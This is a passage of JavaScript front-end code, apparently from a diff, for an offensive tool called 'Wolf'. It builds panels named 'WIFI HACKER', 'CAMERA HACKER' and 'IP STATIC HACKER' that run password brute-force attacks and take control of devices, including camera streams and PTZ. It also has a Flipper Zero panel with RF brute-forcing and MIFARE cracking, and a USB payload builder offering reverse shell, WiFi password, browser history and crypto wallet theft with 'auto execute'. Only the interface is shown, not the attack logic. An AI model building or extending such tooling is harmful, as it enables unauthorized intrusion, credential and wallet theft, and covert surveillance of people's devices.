+      usb: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2v10M6 6l6 6 6-6M9 22h6"/></svg>`,
+      ad: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="10"/><path d="M2 12h20M12 2a15 15 0 0 1 0 20M12 2a15 15 0 0 0 0 20"/></svg>`,
+      k8s: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="3"/><path d="M12 2v6M12 16v6M2 12h6M16 12h6"/></svg>`,
+      homeassistant: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/><path d="M9 22V12h6v10"/></svg>`,
+      memcached: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2L2 7l10 5 10-5-10-5z"/><path d="M2 17l10 5 10-5M2 12l10 5 10-5"/></svg>`,
+      adcs: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><polyline points="14 2 14 8 20 8"/><path d="M9 15l2 2 4-4"/></svg>`,
+      tracker: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="10"/><circle cx="12" cy="12" r="3"/><path d="M12 2v4M12 18v4M2 12h4M18 12h4"/></svg>`,
+      remote: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2z"/><path d="M2 12h20M12 2a15 15 0 0 1 0 20 15 15 0 0 1 0-20z"/></svg>`,
+      lock: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/><circle cx="12" cy="16" r="1" fill="currentColor"/></svg>`,
+      beacon: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="3"/><path d="M12 2v4M12 18v4M2 12h4M18 12h4M5 5l3 3M16 16l3 3M5 19l3-3M16 8l3-3"/></svg>`,
+      networkmap: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="6" cy="6" r="2"/><circle cx="18" cy="6" r="2"/><circle cx="6" cy="18" r="2"/><circle cx="18" cy="18" r="2"/><circle cx="12" cy="12" r="2"/><path d="M6 6l6 6M18 6l-6 6M6 18l6-6M18 18l-6-6"/></svg>`,
+      securityscore: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="M9 12l2 2 4-4"/></svg>`,
+      monitoring: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="3" width="20" height="14" rx="2"/><path d="M8 21h8M12 17v4M6 9l2 3 3-3 3 5 4-4"/></svg>`,
+      backup: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="17 8 12 3 7 8"/><line x1="12" y1="3" x2="12" y2="15"/></svg>`,
+      wifipro: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><path d="M12 20v-6M9 17l3 3 3-3"/></svg>`,
+      vpnpro: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/><path d="M12 16v2"/></svg>`,
+      shodan: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="11" cy="11" r="8"/><path d="m21 21-4.3-4.3"/><path d="M8 11h6M11 8v6"/></svg>`,
+      censys: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="3" y="4" width="18" height="16" rx="2"/><path d="M7 8h10M7 12h10M7 16h6"/></svg>`,
+      mass: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="6" cy="6" r="2"/><circle cx="12" cy="6" r="2"/><circle cx="18" cy="6" r="2"/><circle cx="6" cy="12" r="2"/><circle cx="12" cy="12" r="2"/><circle cx="18" cy="12" r="2"/><circle cx="6" cy="18" r="2"/><circle cx="12" cy="18" r="2"/><circle cx="18" cy="18" r="2"/></svg>`,
+      subdomain: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="4" r="2"/><circle cx="6" cy="12" r="2"/><circle cx="18" cy="12" r="2"/><circle cx="6" cy="20" r="2"/><circle cx="18" cy="20" r="2"/><path d="M12 6v4M12 10l-4 2M12 10l4 2M6 14v4M18 14v4"/></svg>`,
+      websecurity: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="3" width="20" height="18" rx="2"/><path d="M2 9h20M8 21V9"/><path d="M16 15l-2-2 2-2M12 15l2-2-2-2"/></svg>`,
+      osint: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="10"/><circle cx="12" cy="12" r="3"/><path d="M12 2v4M12 18v4M2 12h4M18 12h4"/></svg>`,
+      breach: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2L3 7l9 5 9-5-9-5z"/><path d="M3 17l9 5 9-5M3 12l9 5 9-5"/></svg>`,
+      socialgraph: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="7" r="3"/><circle cx="5" cy="17" r="3"/><circle cx="19" cy="17" r="3"/><path d="M12 10l-5 5M12 10l5 5"/></svg>`,
+      digitalfootprint: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2C8 2 6 5 6 8c0 4 4 5 4 8 0 2-2 4-2 6h8c0-2-2-4-2-6 0-3 4-4 4-8 0-3-2-6-6-6z"/></svg>`,
+      exploit: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M14.5 4l6 6-9 9H5v-6.5z"/><path d="M5 19l3-3M13 7l4 4M18 2l4 4"/></svg>`,
+      pivot: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="4" cy="12" r="2"/><circle cx="20" cy="6" r="2"/><circle cx="20" cy="18" r="2"/><path d="M6 12h4M10 12l8-6M10 12l8 6"/></svg>`,
+      advanced: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2l2 7h7l-5.5 4 2 7L12 16l-5.5 4 2-7L3 9h7z"/></svg>`,
+      ai: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="10"/><path d="M12 6v6l4 2"/><circle cx="12" cy="12" r="2" fill="currentColor"/></svg>`,
+      automation: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2v4M12 18v4M4.93 4.93l2.83 2.83M16.24 16.24l2.83 2.83M2 12h4M18 12h4M4.93 19.07l2.83-2.83M16.24 7.76l2.83-2.83"/><circle cx="12" cy="12" r="3"/></svg>`,
+      aireport: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><polyline points="14 2 14 8 20 8"/><path d="M8 13h8M8 17h6"/></svg>`,
+      cloudscanner: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M18 10h-1.26A8 8 0 1 0 9 20h9a5 5 0 0 0 0-10z"/><circle cx="12" cy="14" r="2"/></svg>`
+    };
+    return icons[id] || `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="8"/></svg>`;
+  }
+
+  // ============ NAVIGATION ============
+  window.openModule = function(id) {
+    $("#homePage").style.display = "none";
+    $$(".panel-view").forEach(p => p.classList.remove("active"));
+    let view = $("#view-" + id);
+    if (!view) {
+      view = buildPanel(id);
+      $("#panelsContainer").appendChild(view);
+    }
+    view.classList.add("active");
+    $("#bottomNav").classList.add("show");
+    window.scrollTo(0, 0);
+  };
+
+  window.goHome = function() {
+    $$(".panel-view").forEach(p => p.classList.remove("active"));
+    $("#homePage").style.display = "flex";
+    $("#bottomNav").classList.remove("show");
+    window.scrollTo(0, 0);
+  };
+
+  function cap(s) { return s.split("-").map(w => w.charAt(0).toUpperCase() + w.slice(1)).join(""); }
+
+  // ============ BUILD PANEL ============
+  function buildPanel(id) {
+    const mod = MODULES.find(m => m.id === id);
+    if (!mod) return document.createElement("div");
+
+    // Special panels
+    if (id === "flipper") return buildFlipperPanel(mod);
+    if (id === "ipstatic") return buildIPStaticPanel(mod);
+    if (id === "wifi") return buildWifiPanel(mod);
+    if (id === "camera") return buildCameraPanel(mod);
+    if (id === "usb") return buildUSBPanel(mod);
+    if (id === "tracker") return buildTrackerPanel(mod);
+
+    // Generic panel for all other modules
+    return buildGenericPanel(mod);
+  }
+
+  function buildGenericPanel(mod) {
+    const div = document.createElement("div");
+    div.className = "panel-view";
+    div.id = "view-" + mod.id;
+    div.innerHTML = `
+      <div class="back-btn" onclick="goHome()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+      </div>
+      <div class="wrap">
+        <header>
+          <h1 class="page-title">
+            <div class="logo-sm ${mod.icon}">${getIconSvg(mod.id)}</div>
+            ${mod.title}
+          </h1>
+          <span class="badge">ONLINE</span>
+        </header>
+
+        <div class="card">
+          <h2><span class="num">1</span> SCAN</h2>
+          <div class="scan-bar">
+            <label><span class="hint">Subnet</span>
+              <input id="${mod.id}Subnet" value="192.168.1"></label>
+            <label style="max-width:90px"><span class="hint">Timeout</span>
+              <input id="${mod.id}Timeout" type="number" value="300"></label>
+          </div>
+          <button id="btnScan${cap(mod.id)}" style="margin-top:8px;width:100%">📡 SCAN</button>
+          <div class="hint" id="${mod.id}ScanHint">Ready...</div>
+          <div class="net-list" id="${mod.id}List">
+            <div class="empty">No scan yet</div>
+          </div>
+        </div>
+
+        <div class="card" id="${mod.id}TestCard" style="display:none">
+          <h2><span class="num">2</span> ATTACK</h2>
+          <div class="hint" id="${mod.id}TargetInfo"></div>
+          <div class="smart-badge" style="margin-top:8px">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+              <path d="M12 2l2 7h7l-5.5 4 2 7L12 16l-5.5 4 2-7L3 9h7z"/>
+            </svg>
+            100 ENGINES • SMART
+          </div>
+          <div class="row" style="margin-top:10px">
+            <label style="flex:1;min-width:120px">
+              <span class="hint">Usernames</span>
+              <input id="${mod.id}Users" value="admin,root,user,guest" style="width:100%">
+            </label>
+          </div>
+          <div class="row" style="margin-top:8px">
+            <label style="flex:1;min-width:110px">
+              <span class="hint">Max PWs</span>
+              <input id="${mod.id}Limit" type="number" value="10000" min="100" max="10000" style="width:100%">
+            </label>
+            <label style="flex:1;min-width:110px">
+              <span class="hint">Timeout</span>
+              <input id="${mod.id}TimeoutTest" type="number" value="1000" min="200" max="5000" style="width:100%">
+            </label>
+          </div>
+          <div class="row" style="margin-top:10px">
+            <button id="btn${cap(mod.id)}Test">▶ LAUNCH</button>
+            <button id="btn${cap(mod.id)}Stop" class="danger" disabled>■ STOP</button>
+          </div>
+          <div id="${mod.id}ResultBox" style="display:none"></div>
+        </div>
+
+        <div class="card" id="${mod.id}ControlCard" style="display:none">
+          <h2><span class="num">3</span> DEVICE CONTROL</h2>
+          <div class="hint" id="${mod.id}ControlTarget"></div>
+          <div class="control-grid" id="${mod.id}ControlGrid"></div>
+        </div>
+      </div>`;
+    setTimeout(() => setupGenericModule(mod), 50);
+    return div;
+  }
+
+  // ============ WIFI PANEL ============
+  function buildWifiPanel(mod) {
+    const div = document.createElement("div");
+    div.className = "panel-view";
+    div.id = "view-wifi";
+    div.innerHTML = `
+      <div class="back-btn" onclick="goHome()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+      </div>
+      <div class="wrap">
+        <header>
+          <h1 class="page-title">
+            <div class="logo-sm ic-wifi">${getIconSvg("wifi")}</div>
+            WIFI HACKER
+          </h1>
+          <span class="badge">ONLINE</span>
+        </header>
+
+        <div class="card">
+          <h2><span class="num">1</span> SCAN NETWORKS</h2>
+          <div class="row">
+            <button id="btnPerm" class="ghost">🔐 PERMISSIONS</button>
+            <button id="btnScanWifi">📡 SCAN</button>
+          </div>
+          <div class="hint" id="wifiScanHint">Ready to scan...</div>
+          <div class="net-list" id="wifiList">
+            <div class="empty">No scan yet</div>
+          </div>
+        </div>
+
+        <div class="card" id="wifiTestCard" style="display:none">
+          <h2><span class="num">2</span> PASSWORD ATTACK</h2>
+          <div class="hint" id="wifiTargetInfo"></div>
+          <div class="smart-badge" style="margin-top:8px">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+              <path d="M12 2l2 7h7l-5.5 4 2 7L12 16l-5.5 4 2-7L3 9h7z"/>
+            </svg>
+            100 ENGINES • SSID-BASED
+          </div>
+          <div class="stats" id="wifiStats" style="display:none">
+            <div class="stat">TRIED<b><span id="wifiTried">0</span>/<span id="wifiTotal">0</span></b></div>
+            <div class="stat">RATE<b><span id="wifiRate">0</span>/s</b></div>
+            <div class="stat">TIME<b id="wifiElapsed">0s</b></div>
+            <div class="stat">PHASE<b id="wifiPhase">—</b></div>
+          </div>
+          <div class="progress" id="wifiProgress"><i id="wifiProgressBar"></i></div>
+          <div class="row">
+            <button id="btnWifiStart">▶ LAUNCH</button>
+            <button id="btnWifiStop" class="danger" disabled>■ STOP</button>
+            <button id="btnWifiReset" class="ghost">↺ RESET</button>
+          </div>
+          <div class="log" id="wifiLog" style="display:none"></div>
+          <div id="wifiResultBox" style="display:none"></div>
+        </div>
+      </div>`;
+    setTimeout(() => setupWifiModule(), 50);
+    return div;
+  }
+
+  // ============ CAMERA PANEL ============
+  function buildCameraPanel(mod) {
+    const div = document.createElement("div");
+    div.className = "panel-view";
+    div.id = "view-camera";
+    div.innerHTML = `
+      <div class="back-btn" onclick="goHome()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+      </div>
+      <div class="wrap">
+        <header>
+          <h1 class="page-title">
+            <div class="logo-sm ic-camera">${getIconSvg("camera")}</div>
+            CAMERA HACKER
+          </h1>
+          <span class="badge">ONLINE</span>
+        </header>
+
+        <div class="card">
+          <h2><span class="num">1</span> SCAN CAMERAS</h2>
+          <div class="scan-bar">
+            <label><span class="hint">Subnet</span>
+              <input id="camSubnet" value="192.168.1"></label>
+            <label style="max-width:90px"><span class="hint">Timeout</span>
+              <input id="camTimeout" type="number" value="300"></label>
+          </div>
+          <button id="btnScanCameras" style="margin-top:8px;width:100%">📡 SCAN NETWORK</button>
+          <div class="hint" id="camScanHint">Ready...</div>
+          <div class="net-list" id="cameraList">
+            <div class="empty">No scan yet</div>
+          </div>
+        </div>
+
+        <div class="card" id="camTestCard" style="display:none">
+          <h2><span class="num">2</span> PASSWORD ATTACK</h2>
+          <div class="hint" id="camTargetInfo"></div>
+          <div class="row" style="margin-top:10px">
+            <label style="flex:1;min-width:140px">
+              <span class="hint">Usernames</span>
+              <input id="camUsernames" value="admin,root,user,guest" style="width:100%">
+            </label>
+          </div>
+          <div class="row" style="margin-top:8px">
+            <label style="flex:1;min-width:110px">
+              <span class="hint">Max PWs</span>
+              <input id="camLimit" type="number" value="10000" min="100" max="10000" style="width:100%">
+            </label>
+            <label style="flex:1;min-width:110px">
+              <span class="hint">Timeout</span>
+              <input id="camTimeoutTest" type="number" value="1000" min="200" max="5000" style="width:100%">
+            </label>
+          </div>
+          <div class="row" style="margin-top:10px">
+            <button id="btnCamTest">▶ LAUNCH</button>
+            <button id="btnCamStop" class="danger" disabled>■ STOP</button>
+          </div>
+          <div id="camResultBox" style="display:none"></div>
+        </div>
+
+        <div class="card" id="camStreamCard" style="display:none">
+          <h2><span class="num">3</span> LIVE STREAM + PTZ</h2>
+          <div class="hint" id="streamInfo"></div>
+          <div id="rtspVideoBox">
+            <div id="rtspPlaceholder">
+              <div>
+                <div style="font-size:2rem">🎥</div>
+                <div style="margin-top:8px">READY TO STREAM</div>
+              </div>
+            </div>
+          </div>
+          <div class="hint" style="margin-top:8px">
+            <b>URL:</b> <span id="streamUrl" style="font-family:var(--mono);font-size:.7rem;word-break:break-all"></span>
+          </div>
+          <div class="row" style="margin-top:10px">
+            <button id="btnPlayStream" class="ok">▶ PLAY</button>
+            <button id="btnStopStream" class="danger">■ STOP</button>
+            <button id="btnSnapshot" class="ghost">📷 SNAPSHOT</button>
+          </div>
+          <details style="margin-top:10px">
+            <summary>🎮 PTZ CONTROL</summary>
+            <div class="ptz-grid">
+              <button data-ptz="upleft">↖</button>
+              <button data-ptz="up">↑</button>
+              <button data-ptz="upright">↗</button>
+              <button data-ptz="left">←</button>
+              <button data-ptz="stop" class="center">■</button>
+              <button data-ptz="right">→</button>
+              <button data-ptz="downleft">↙</button>
+              <button data-ptz="down">↓</button>
+              <button data-ptz="downright">↘</button>
+            </div>
+            <div class="row" style="margin-top:8px">
+              <button data-ptz="zoomin" class="ghost">🔍+ ZOOM IN</button>
+              <button data-ptz="zoomout" class="ghost">🔍- ZOOM OUT</button>
+            </div>
+          </details>
+        </div>
+      </div>`;
+    setTimeout(() => setupCameraModule(), 50);
+    return div;
+  }
+
+  // ============ FLIPPER PANEL ============
+  function buildFlipperPanel(mod) {
+    const div = document.createElement("div");
+    div.className = "panel-view";
+    div.id = "view-flipper";
+    div.innerHTML = `
+      <div class="back-btn" onclick="goHome()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+      </div>
+      <div class="wrap">
+        <header>
+          <h1 class="page-title">
+            <div class="logo-sm ic-flipper">${getIconSvg("flipper")}</div>
+            FLIPPER ZERO
+          </h1>
+          <span class="badge">110 FEATURES</span>
+        </header>
+
+        <div class="tab-bar">
+          <button class="tab-btn active" onclick="switchSubPanel('flipper','subghz')">SubGHz</button>
+          <button class="tab-btn" onclick="switchSubPanel('flipper','rfid')">RFID</button>
+          <button class="tab-btn" onclick="switchSubPanel('flipper','nfc')">NFC</button>
+          <button class="tab-btn" onclick="switchSubPanel('flipper','ir')">IR</button>
+          <button class="tab-btn" onclick="switchSubPanel('flipper','badusb')">BadUSB</button>
+          <button class="tab-btn" onclick="switchSubPanel('flipper','tools')">Tools</button>
+        </div>
+
+        <div class="sub-panel active" id="flipper-subghz">
+          <div class="card">
+            <h2><span class="num">1</span> SUB-GHZ</h2>
+            <div class="row">
+              <button id="btnFlipperScan" class="ok">📡 ANALYZE</button>
+              <button id="btnFlipperStop" class="danger" disabled>■ STOP</button>
+            </div>
+            <div class="row" style="margin-top:8px">
+              <button id="btnSpectrumAnalyzer" class="ghost">📊 SPECTRUM</button>
+              <button id="btnFrequencyScanner" class="ghost">🔍 SCANNER</button>
+            </div>
+            <div class="hint" id="flipperHint">Ready...</div>
+            <div class="stats" id="flipperStats" style="display:none">
+              <div class="stat">FREQ<b>4</b></div>
+              <div class="stat">SIGNAL<b><span id="flipperSignal">0</span>%</b></div>
+              <div class="stat">SCANS<b><span id="flipperCount">0</span></b></div>
+            </div>
+            <div class="terminal" id="flipperTerminal">WOLF FLIPPER READY...
+</div>
+          </div>
+          <div class="card">
+            <h2><span class="num">2</span> RF READ / EMULATE</h2>
+            <div class="row">
+              <label><span class="hint">Frequency</span>
+                <select id="rfFreq" style="width:100%">
+                  <option value="315">315 MHz</option>
+                  <option value="433" selected>433 MHz</option>
+                  <option value="868">868 MHz</option>
+                  <option value="915">915 MHz</option>
+                </select>
+              </label>
+            </div>
+            <div class="row" style="margin-top:8px">
+              <button id="btnRfRead" class="ok">📡 READ</button>
+              <button id="btnRfDecode" class="ghost">🔓 DECODE</button>
+              <button id="btnRfBrute" class="ghost">💥 BRUTE</button>
+            </div>
+            <div id="rfReadResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+
+        <div class="sub-panel" id="flipper-rfid">
+          <div class="card">
+            <h2><span class="num">1</span> RFID (125 kHz)</h2>
+            <button id="btnRfid" class="ok" style="width:100%">📇 READ RFID</button>
+            <div id="rfidResult" style="margin-top:10px"></div>
+          </div>
+          <div class="card">
+            <h2><span class="num">2</span> RFID BRUTE</h2>
+            <div class="row">
+              <input id="rfidUid" placeholder="UID (hex)" value="01020304" style="flex:1">
+              <input id="rfidLimit" type="number" value="1000" min="100" max="10000" style="max-width:100px">
+            </div>
+            <button id="btnRfidBrute" class="ok" style="margin-top:8px;width:100%">▶ START BRUTE</button>
+            <div id="rfidBruteResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+
+        <div class="sub-panel" id="flipper-nfc">
+          <div class="card">
+            <h2><span class="num">1</span> NFC (13.56 MHz)</h2>
+            <div class="row">
+              <button id="btnNfc" class="ok">📱 READ NFC</button>
+              <button id="btnNfcKeyFinder" class="ghost">🔑 KEY FINDER</button>
+              <button id="btnNfcCrack" class="danger">💥 MIFARE CRACK</button>
+            </div>
+            <div id="nfcResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+
+        <div class="sub-panel" id="flipper-ir">
+          <div class="card">
+            <h2><span class="num">1</span> INFRARED</h2>
+            <div class="row">
+              <input id="irCode" placeholder="IR code (hex)" value="0x20DF10EF">
+              <select id="irProtocol" style="max-width:120px">
+                <option>NEC</option><option>Samsung</option>
+                <option>Sony</option><option>LG</option>
+                <option>RC5</option><option>RC6</option>
+              </select>
+            </div>
+            <div class="row" style="margin-top:8px">
+              <button id="btnIr" class="ok">📡 SEND IR</button>
+              <button id="btnTvBGone" class="danger">📺 TV-B-GONE</button>
+            </div>
+            <div id="irResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+
+        <div class="sub-panel" id="flipper-badusb">
+          <div class="card">
+            <h2><span class="num">1</span> BAD USB</h2>
+            <div class="row">
+              <select id="badusbPayload" style="width:100%">
+                <option value="powershell">PowerShell</option>
+                <option value="wifi">WiFi Passwords</option>
+                <option value="reverse_shell">Reverse Shell</option>
+                <option value="browser_history">Browser History</option>
+                <option value="crypto_wallet">Crypto Wallet</option>
+              </select>
+            </div>
+            <button id="btnBadusbRun" class="ok" style="margin-top:8px;width:100%">▶ RUN DUCKY</button>
+            <div id="badusbResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+
+        <div class="sub-panel" id="flipper-tools">
+          <div class="card">
+            <h2><span class="num">1</span> TOOLS</h2>
+            <div class="row">
+              <input id="hashInput" placeholder="Text" style="flex:2">
+              <select id="hashAlgo" style="max-width:120px">
+                <option>MD5</option><option>SHA-1</option>
+                <option>SHA-256</option><option>SHA-512</option>
+              </select>
+            </div>
+            <button id="btnHash" class="ok" style="margin-top:8px;width:100%">🔐 HASH</button>
+            <div id="hashResult" style="margin-top:10px"></div>
+            <button id="btnUUID" class="ghost" style="margin-top:8px;width:100%">🎲 GENERATE UUID</button>
+            <div id="uuidResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+      </div>`;
+    setTimeout(() => setupFlipperModule(), 50);
+    return div;
+  }
+
+  // ============ IP STATIC PANEL ============
+  function buildIPStaticPanel(mod) {
+    const div = document.createElement("div");
+    div.className = "panel-view";
+    div.id = "view-ipstatic";
+    div.innerHTML = `
+      <div class="back-btn" onclick="goHome()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+      </div>
+      <div class="wrap">
+        <header>
+          <h1 class="page-title">
+            <div class="logo-sm ic-ipstatic">${getIconSvg("ipstatic")}</div>
+            IP STATIC HACKER
+          </h1>
+          <span class="badge">BILLBOARD</span>
+        </header>
+
+        <div class="card">
+          <h2><span class="num">1</span> SCAN ALL DEVICES</h2>
+          <div class="scan-bar">
+            <label><span class="hint">Subnet</span>
+              <input id="ipSubnet" value="192.168.1"></label>
+            <label style="max-width:90px"><span class="hint">Timeout</span>
+              <input id="ipTimeout" type="number" value="300"></label>
+          </div>
+          <button id="btnScanIP" style="margin-top:8px;width:100%">📡 SCAN ALL + ARP</button>
+          <div class="hint" id="ipScanHint">Ready...</div>
+          <div class="net-list" id="ipList">
+            <div class="empty">No devices yet</div>
+          </div>
+          <div class="row" style="margin-top:10px">
+            <button id="btnSaveIP" class="ghost">💾 SAVE</button>
+            <button id="btnLoadIP" class="ghost">📂 LOAD</button>
+          </div>
+        </div>
+
+        <div class="card" id="ipTestCard" style="display:none">
+          <h2><span class="num">2</span> ATTACK DEVICE</h2>
+          <div class="hint" id="ipTargetInfo"></div>
+          <div class="row" style="margin-top:10px">
+            <label style="flex:1;min-width:140px">
+              <span class="hint">Usernames</span>
+              <input id="ipUsers" value="admin,root,user,guest,administrator" style="width:100%">
+            </label>
+          </div>
+          <div class="row" style="margin-top:8px">
+            <label style="flex:1;min-width:110px">
+              <span class="hint">Max PWs</span>
+              <input id="ipLimit" type="number" value="10000" min="100" max="10000" style="width:100%">
+            </label>
+            <label style="flex:1;min-width:110px">
+              <span class="hint">Timeout</span>
+              <input id="ipTimeoutTest" type="number" value="1000" min="200" max="5000" style="width:100%">
+            </label>
+          </div>
+          <div class="row" style="margin-top:10px">
+            <button id="btnIPTest">▶ LAUNCH</button>
+            <button id="btnIPStop" class="danger" disabled>■ STOP</button>
+          </div>
+          <div id="ipResultBox" style="display:none"></div>
+        </div>
+
+        <div class="card" id="ipControlCard" style="display:none">
+          <h2><span class="num">3</span> DEVICE PANEL</h2>
+          <div class="hint" id="ipControlTarget"></div>
+          <div class="control-grid" id="ipControlGrid"></div>
+        </div>
+      </div>`;
+    setTimeout(() => setupIPStaticModule(), 50);
+    return div;
+  }
+
+  // ============ USB PANEL ============
+  function buildUSBPanel(mod) {
+    const div = document.createElement("div");
+    div.className = "panel-view";
+    div.id = "view-usb";
+    div.innerHTML = `
+      <div class="back-btn" onclick="goHome()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+      </div>
+      <div class="wrap">
+        <header>
+          <h1 class="page-title">
+            <div class="logo-sm ic-usb">${getIconSvg("usb")}</div>
+            USB AUTO-COLLECTOR
+          </h1>
+          <span class="badge">7 METHODS</span>
+        </header>
+
+        <div class="card">
+          <h2><span class="num">1</span> DETECT METHODS</h2>
+          <button id="btnDetectMethods" class="ok" style="width:100%">🤖 AUTO DETECT</button>
+          <div class="hint" id="usbMethodsHint">Click to detect available methods</div>
+          <div id="usbMethodsList" style="margin-top:10px"></div>
+        </div>
+
+        <div class="card">
+          <h2><span class="num">2</span> PAYLOAD BUILDER</h2>
+          <div class="row">
+            <select id="usbPayloadType" style="width:100%">
+              <option value="powershell">PowerShell</option>
+              <option value="wifi">WiFi Passwords</option>
+              <option value="reverse_shell">Reverse Shell</option>
+              <option value="browser_history">Browser History</option>
+              <option value="crypto_wallet">Crypto Wallet</option>
+            </select>
+          </div>
+          <button id="btnBuildPayload" class="ok" style="margin-top:8px;width:100%">📝 BUILD PAYLOAD</button>
+          <div class="terminal" id="usbPayloadPreview" style="margin-top:10px;display:none"></div>
+        </div>
+
+        <div class="card">
+          <h2><span class="num">3</span> AUTO EXECUTE</h2>
+          <button id="btnAutoExecute" class="danger" style="width:100%">🤖 AUTO EXECUTE</button>
+          <div id="usbExecuteResult" style="margin-top:10px"></div>
+        </div>
+
+        <div class="card">
+          <h2><span class="num">4</span> BUILT-IN PAYLOADS</h2>
+          <button id="btnLoadBuiltin" class="ghost" style="width:100%">📋 LOAD BUILTIN</button>
+          <div id="usbBuiltinResult" style="margin-top:10px"></div>
+        </div>
+      </div>`;
+    setTimeout(() => setupUSBModule(), 50);
+    return div;
+  }
+
+  // ============ TRACKER PANEL ============
+  function buildTrackerPanel(mod) {
+    const div = document.createElement("div");
+    div.className = "panel-view";
+    div.id = "view-tracker";
+    div.innerHTML = `
+      <div class="back-btn" onclick="goHome()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+      </div>
+      <div class="wrap">
+        <header>
+          <h1 class="page-title">
+            <div class="logo-sm ic-tracker">${getIconSvg("tracker")}</div>
+            WOLF TRACKER
+          </h1>
+          <span class="badge">OSINT + GPS</span>
+        </header>
+
+        <div class="tab-bar">
+          <button class="tab-btn active" onclick="switchSubPanel('tracker','self')">Self</button>
